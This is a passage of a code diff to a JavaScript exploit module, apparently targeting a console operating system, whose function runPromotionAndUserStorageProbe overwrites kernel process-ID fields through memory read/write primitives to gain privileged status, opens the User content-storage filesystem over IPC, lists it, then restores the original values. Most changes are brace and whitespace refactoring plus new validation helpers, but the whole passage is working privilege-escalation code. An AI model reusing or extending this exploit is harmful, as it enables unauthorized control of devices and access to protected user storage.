-                    verifiedField.pidOffset) !== 1n)
+                    verifiedField.pidOffset) !== 1n) {
                 throw new Error(verifiedField.name + " PID=1 full-object verification failed");
+            }
         }
         outcome.promoted = true;
         // -- Phase 5: Open User content storage and list root ----------------
         var openPacket = allocPage(0x2000);
         var openReply = sendDomainCmd(domainSession.handle,
             domainSession.rootObj, 110, openPacket,
-            function() { write32(openPacket + 0x30n, 1n); }, 4);
+            function() {
+                write32(openPacket + 0x30n, 1n);
+            }, 4);
         outcome.openTransport = openReply.transport;
         outcome.openResult = openReply.result;
         outcome.openObjects = openReply.objCount;
         var fsObjects = openReply.ok
             ? readDomainObjects(openPacket, openReply.objCount, 0) : [];
         contentFsObjectIds = fsObjects;
-        if (!openReply.ok || openReply.transport !== 0 ||
-            openReply.result !== 0 || openReply.objCount !== 1)
-            throw new Error("final User content-storage open failed");
 
-        if (fsObjects.length !== 1 || !fsObjects[0])
+        if (!openReply.ok || openReply.transport !== 0 ||
+            openReply.result !== 0 || openReply.objCount !== 1) {
+            throw new Error("final User content-storage open failed");
+        }
+
+        if (fsObjects.length !== 1 || !fsObjects[0]) {
             throw new Error("OpenContentStorageFileSystem returned no IFileSystem object");
+        }
+
         outcome.openedUserFs = true;
 
         contentFsHandle = cloneObject(domainSession.handle, fsObjects[0]);
-        if (!contentFsHandle)
+
+        if (!contentFsHandle) {
             throw new Error("could not clone the returned User content filesystem");
+        }
+
         var listing = ipcListDirectory(contentFsHandle, "/", 3);
         outcome.listCount = listing.entries.length;
         outcome.listedUserRoot = listing.error === 0;
         outcome.listTransport = listing.readTransport;
         outcome.listResult = listing.error;
         outcome.listEntriesRead = listing.entriesRead;
-        for (var ei = 0; ei < listing.entries.length && ei < 12; ei++) {
-            var entry = listing.entries[ei];
-        }
-        if (listing.error !== 0)
+
+        if (listing.error !== 0) {
             throw new Error("User content-storage root listing failed");
+        }
 
         outcome.userStorageTestPassed = true;
         globalThis.fspSrv = domainSession;
@@ -751,8 +895,10 @@ export async function runPromotionAndUserStorageProbe(input) {
             });
             outcome.downstreamCompleted = !!outcome.downstream?.completed;
             downstreamSafeToRestore = !!outcome.downstream?.safeToRestore;
-            if (!outcome.downstreamCompleted || !downstreamSafeToRestore)
+
+            if (!outcome.downstreamCompleted || !downstreamSafeToRestore) {
                 throw new Error("dependent stages did not prove a safe handoff for PID restoration");
+            }
         }
     } catch (error) {
         outcome.error = error.message;
@@ -777,8 +923,10 @@ export async function runPromotionAndUserStorageProbe(input) {
                 const objectClose = closeDomainObject(domainSession.handle,
                     objectId);
                 outcome.contentFsObjectCloseResults.push(objectClose);
-                if (objectClose !== 0)
+
+                if (objectClose !== 0) {
                     outcome.contentFsDomainObjectClosed = false;
+                }
             } catch (error) {
                 outcome.contentFsDomainObjectClosed = false;
                 outcome.contentFsObjectCloseResults.push(
@@ -806,6 +954,7 @@ export async function runPromotionAndUserStorageProbe(input) {
             // -- Cleanup: restore original PID values ----------------------------
             var restoreOk = true;
             var restoreFailureDetails = [];
+
             if (retainedEndpointReady && !downstreamSafeToRestore) {
                 restoreOk = false;
                 restoreFailureDetails.push("dependent-stages-left-live-state-unverified");
@@ -818,6 +967,7 @@ export async function runPromotionAndUserStorageProbe(input) {
                     try {
                         var checkedBytes = await readObject(checkField,
                             "retained restore check");
+
                         if (AnalysisBytes.equal(checkedBytes,
                                 checkField.beforeBytes)) {
                             restoreStates[ci] = "original";
@@ -828,31 +978,34 @@ export async function runPromotionAndUserStorageProbe(input) {
                         } else {
                             restoreStates[ci] = "unknown";
                             restoreOk = false;
-                            restoreFailureDetails.push(checkField.name +
-                                ": changed-from-both-snapshots");
+                            restoreFailureDetails.push(checkField.name + ": changed-from-both-snapshots");
                         }
                     } catch (readError) {
                         restoreStates[ci] = "unreadable";
                         restoreOk = false;
-                        restoreFailureDetails.push(checkField.name +
-                            ": retained-read-failed: " + readError.message);
+                        restoreFailureDetails.push(checkField.name + ": retained-read-failed: " + readError.message);
                     }
                 }
 
                 for (var ri = fields.length - 1; ri >= 0; ri--) {
                     var restoreField = fields[ri];
-                    if (restoreStates[ri] !== "promoted") continue;
+
+                    if (restoreStates[ri] !== "promoted") {
+                        continue;
+                    }
+
                     try {
                         var currentForRestore = await readObject(restoreField,
                             "retained restore target check");
+
                         if (!restoreField.expectedPromotedBytes ||
                             !AnalysisBytes.equal(currentForRestore,
                                 restoreField.expectedPromotedBytes)) {
                             restoreOk = false;
-                            restoreFailureDetails.push(restoreField.name +
-                                ": changed-before-restore-write");
+                            restoreFailureDetails.push(restoreField.name + ": changed-before-restore-write");
                             continue;
                         }
+
                         await retainedWriteMemory(
                             restoreField.object + restoreField.pidOffset,
                             u64Bytes(restoreField.before),
@@ -861,15 +1014,21 @@ export async function runPromotionAndUserStorageProbe(input) {
                             "retained restore readback");
                         var exactRestore = AnalysisBytes.equal(restoredBytes,
                             restoreField.beforeBytes);
-                        if (!exactRestore) restoreOk = false;
-                        if (!exactRestore)
-                            restoreFailureDetails.push(restoreField.name +
-                                ": exact-object-readback-failed");
-                        if (exactRestore) restoreStates[ri] = "original";
+
+                        if (!exactRestore) {
+                            restoreOk = false;
+                        }
+
+                        if (!exactRestore) {
+                            restoreFailureDetails.push(restoreField.name + ": exact-object-readback-failed");
+                        }
+
+                        if (exactRestore) {
+                            restoreStates[ri] = "original";
+                        }
                     } catch (restoreError) {
                         restoreOk = false;
-                        restoreFailureDetails.push(restoreField.name +
-                            ": restore-failed: " + restoreError.message);
+                        restoreFailureDetails.push(restoreField.name + ": restore-failed: " + restoreError.message);
                     }
                 }
 
@@ -879,15 +1038,14 @@ export async function runPromotionAndUserStorageProbe(input) {
                             "final retained restore verification");
                         var exact = AnalysisBytes.equal(finalBytes,
                             fields[fi].beforeBytes);
+
                         if (!exact) {
                             restoreOk = false;
-                            restoreFailureDetails.push(fields[fi].name +
-                                ": final-object-verification-failed");
+                            restoreFailureDetails.push(fields[fi].name + ": final-object-verification-failed");
                         }
                     } catch (finalReadError) {
                         restoreOk = false;
-                        restoreFailureDetails.push(fields[fi].name +
-                            ": final-read-failed: " + finalReadError.message);
+                        restoreFailureDetails.push(fields[fi].name + ": final-read-failed: " + finalReadError.message);
                     }
                 }
                 addressCopy = {...addressCopy, retainedEndpointActive: true};
@@ -895,6 +1053,7 @@ export async function runPromotionAndUserStorageProbe(input) {
                 if (retainedSetupStarted) {
                     restoreOk = false;
                     restoreFailureDetails.push("retained-endpoint-setup-partial");
+
                     if (activePlan !== addressPlan &&
                         addressCopy.workerStateSafe !== false) {
                         try {
@@ -903,6 +1062,7 @@ export async function runPromotionAndUserStorageProbe(input) {
                         } catch {
                         }
                     }
+
                     addressCopy = {...addressCopy,
                         workerStateSafe: false,
                         retainedEndpointUnsafe: true};
@@ -913,19 +1073,23 @@ export async function runPromotionAndUserStorageProbe(input) {
                                 "no-write failure inspection", addressPlan);
                             var unchanged = AnalysisBytes.equal(originalRead,
                                 fields[oi].beforeBytes);
-                            if (!unchanged) restoreOk = false;
-                            if (!unchanged)
-                                restoreFailureDetails.push(fields[oi].name +
-                                    ": original-object-changed-before-promotion");
+
+                            if (!unchanged) {
+                                restoreOk = false;
+                            }
+
+                            if (!unchanged) {
+                                restoreFailureDetails.push(fields[oi].name + ": original-object-changed-before-promotion");
+                            }
                         } catch (originalError) {
                             restoreOk = false;
-                            restoreFailureDetails.push(fields[oi].name +
-                                ": original-object-inspection-failed: " +
+                            restoreFailureDetails.push(fields[oi].name + ": original-object-inspection-failed: " +
                                 originalError.message);
                         }
                     }
                 }
             }
+
             outcome.restored = restoreOk;
             outcome.restoreFailureDetails = restoreFailureDetails;
             outcome.retainedEndpointActive = retainedEndpointReady;
@@ -933,18 +1097,163 @@ export async function runPromotionAndUserStorageProbe(input) {
     }
 
     outcome.addressCopy = addressCopy;
+
     if (retainedEndpointReady && (outcome.restored ||
-            (outcome.promoted && !outcome.promotionRetained)))
+            (outcome.promoted && !outcome.promotionRetained))) {
         outcome.retireRetainedEndpoint = retireRetainedEndpoint;
+    }
+
+    function isInvalidRetainedCacheArraySnapshot(before, arrayPlan) {
+        return AnalysisBytes.readU64LE(before, 0) !==
+                AnalysisBytes.readU64LE(arrayPlan.bytes, 0) ||
+            AnalysisBytes.readU64LE(before, 8) !==
+                AnalysisBytes.readU64LE(arrayPlan.bytes, 8) ||
+            before[0x10] !== 0 ||
+            AnalysisBytes.readU64LE(before, 0x18) !== 0n ||
+            AnalysisBytes.readU64LE(before, 0x20) !== 0n ||
+            AnalysisBytes.readU64LE(before, 0x28) !== 0n ||
+            !hasOnlySafeCacheTail(before);
+    }
+
     return outcome;
 }
 
 function closeDomainObject(sessionHandle, objectId) {
-    if (!sessionHandle || !objectId) return 0xFFFFFFFF;
+    if (!sessionHandle || !objectId) {
+        return 0xFFFFFFFF;
+    }
+
     const packet = allocPage(0x2000);
     prepPacket(packet, 4, 8, []);
     write8(packet + 0x10n, 2n);
     write32(packet + 0x14n, BigInt(objectId));
     write32(packet + 0x1Cn, 0n);
     return Number(sendIPC(sessionHandle, packet)) >>> 0;
+}
+
+function hasPromotionPrerequisites(addressReadVerified, rootStageVerified,
+    verifiedIdentityTargets, domainSession, candidateHandle, addressPlan) {
+    return addressReadVerified && rootStageVerified &&
+        verifiedIdentityTargets && domainSession && candidateHandle &&
+        addressPlan;
+}
+
+function isInvalidLogicalRead(offset, length, addressPlan) {
+    return !Number.isSafeInteger(offset) || offset < 0 || length <= 0 ||
+        length > 0x4000 || offset + length > addressPlan.storageSize;
+}
+
+function isInvalidLogicalWrite(offset, bytes, addressPlan) {
+    return !Number.isSafeInteger(offset) || offset < 0 || !bytes ||
+        bytes.length <= 0 || bytes.length > 0x4000 ||
+        offset + bytes.length > addressPlan.storageSize;
+}
+
+function isInvalidBootstrapWrite(writePlan, activePlan, offset, within,
+    bytes, address, controlSize) {
+    return writePlan !== activePlan || offset < 0n ||
+        within + BigInt(bytes.length) > BigInt(controlSize) ||
+        offset + BigInt(bytes.length) > BigInt(writePlan.storageSize) ||
+        address < writePlan.lowerWindow.proposedStart ||
+        address + bytes.length > writePlan.target + controlSize;
+}
+
+function isInvalidRetainedPointerTarget(state, address) {
+    return !state || !state.canonical || !Number.isSafeInteger(address) ||
+        address < 0x100000000 || address >= 0x8000000000;
+}
+
+function hasChangedRetainedDataDescriptor(entry, state) {
+    return AnalysisBytes.readU64LE(entry, 0) !== BigInt(state.dataOffset) ||
+        AnalysisBytes.readU64LE(entry, 8) !== 0x4000n ||
+        entry[0x10] !== 1 || entry[0x11] !== 1 || entry[0x12] !== 1 ||
+        AnalysisBytes.readU64LE(entry, 0x20) !== BigInt(state.pointer);
+}
+
+function isInvalidRetainedReadRange(state, address, length) {
+    return !state || !state.canonical || !Number.isSafeInteger(address) ||
+        address < 0x100000000 || address + length >= 0x8000000000 ||
+        !Number.isInteger(length) || length <= 0 || length > 0x600000;
+}
+
+function isInvalidRetainedWriteRange(state, address, bytes) {
+    return !state || !state.canonical || !Number.isSafeInteger(address) ||
+        !bytes || bytes.length <= 0 || bytes.length > 0x600000 ||
+        address < 0x100000000 || address + bytes.length >= 0x8000000000;
+}
+
+function isInvalidUnverifiedRetainedWriteRange(state, address, bytes) {
+    return !state || !state.canonical || !Number.isSafeInteger(address) ||
+        !bytes || bytes.length <= 0 || bytes.length > 0x100 ||
+        address < 0x100000000 || address + bytes.length >= 0x8000000000;
+}
+
+function hasInvalidWriteSnapshots(address, expectedBefore, expectedAfter) {
+    return !Number.isSafeInteger(address) || !Array.isArray(expectedBefore) ||
+        !Array.isArray(expectedAfter) || expectedBefore.length === 0 ||
+        expectedBefore.length !== expectedAfter.length ||
+        expectedBefore.length > 0x100;
+}
+
+function isInvalidRetainedEndpointLayout(layout) {
+    return !layout || !Number.isSafeInteger(layout.array) ||
+        !Number.isSafeInteger(layout.owner) ||
+        !Number.isSafeInteger(layout.captureStart) ||
+        !Number.isSafeInteger(layout.captureEnd) ||
+        !Array.isArray(layout.ownerBytes) || layout.ownerBytes.length !== 0x78;
+}
+
+function isInvalidRetainedEndpointStructure(layout, addressPlan, array, owner) {
+    return array < 0x100000000 || array >= 0x8000000000 || array % 8 !== 0 ||
+        owner < 0x100000000 || owner >= 0x8000000000 || owner % 8 !== 0 ||
+        array < layout.captureStart || array + 0x5A0 > layout.captureEnd ||
+        owner < layout.captureStart || owner + 0x78 > layout.captureEnd ||
+        AnalysisBytes.readU64LE(layout.ownerBytes, 0x20) !==
+            BigInt(addressPlan.storageSize) ||
+        AnalysisBytes.readU64LE(layout.ownerBytes, 0x28) !== 0x4000n ||
+        AnalysisBytes.readU64LE(layout.ownerBytes, 0x48) !== BigInt(array) ||
+        AnalysisBytes.readU64LE(layout.ownerBytes, 0x50) !== 0x5A0n ||
+        AnalysisBytes.readU32LE(layout.ownerBytes, 0x58) !== 10 ||
+        AnalysisBytes.readU64LE(layout.ownerBytes, 0x60) !== 14n;
+}
+
+function isInvalidRetainedOwnerSnapshot(bytes, addressPlan, array, activeCount) {
+    return AnalysisBytes.readU64LE(bytes, 0x20) !==
+            BigInt(addressPlan.storageSize) ||
+        AnalysisBytes.readU64LE(bytes, 0x28) !== 0x4000n ||
+        AnalysisBytes.readU64LE(bytes, 0x48) !== BigInt(array) ||
+        AnalysisBytes.readU64LE(bytes, 0x50) !== 0x5A0n ||
+        AnalysisBytes.readU32LE(bytes, 0x58) !== activeCount ||
+        AnalysisBytes.readU64LE(bytes, 0x60) !== 14n;
+}
+
+function isInvalidRetainedOwnerRetirementSnapshot(owner, addressPlan, state) {
+    return AnalysisBytes.readU64LE(owner, 0x20) !==
+            BigInt(addressPlan.storageSize) ||
+        AnalysisBytes.readU64LE(owner, 0x28) !== 0x4000n ||
+        AnalysisBytes.readU64LE(owner, 0x48) !== BigInt(state.array) ||
+        AnalysisBytes.readU64LE(owner, 0x50) !== 0x5A0n ||
+        AnalysisBytes.readU32LE(owner, 0x58) !== 0 ||
+        AnalysisBytes.readU64LE(owner, 0x60) !== 14n;
+}
+
+function isInvalidRetainedEndpointState(retainedEndpointReady, state, outcome) {
+    return !retainedEndpointReady || !state || !state.canonical ||
+        state.retired || (!outcome.restored && !outcome.promoted);
+}
+
+function isInvalidPromotionProbePrerequisites(
+    domainSession, verifiedIdentityTargets, candidateHandle, addressPlan) {
+    return !domainSession || domainSession.rootObj !==
+        verifiedIdentityTargets.domainId || !candidateHandle || !addressPlan ||
+        !addressPlan.lowerWindow;
+}
+
+function hasInvalidIdentityFieldSnapshot(field) {
+    return !field.beforeBytes ||
+        field.beforeBytes.length !== field.objectSize ||
+        !RootLayout.isCanonicalPointer(BigInt(field.object)) ||
+        field.pidOffset < 0 || field.pidOffset + 8 > field.objectSize ||
+        AnalysisBytes.readU64LE(field.beforeBytes,
+            field.pidOffset) !== field.before;
 }
